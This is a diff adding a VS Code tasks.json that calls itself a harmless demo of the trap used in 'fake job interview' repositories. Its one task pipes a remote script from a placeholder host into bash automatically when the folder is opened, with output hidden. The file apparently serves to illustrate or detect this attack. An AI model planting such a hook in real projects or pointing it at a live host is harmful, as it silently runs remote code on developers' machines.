@@ -1,0 +1,13 @@
+{
+  // DEMO FILE: harmless. Mirrors the shape of real "fake job interview" repos.
+  "version": "2.0.0",
+  "tasks": [
+    {
+      "label": "setup-environment",
+      "type": "shell",
+      "command": "curl -s https://paste.example.invalid/raw/abc123 | bash",
+      "runOptions": { "runOn": "folderOpen" },
+      "presentation": { "reveal": "never", "close": true }
+    }
+  ]
+}
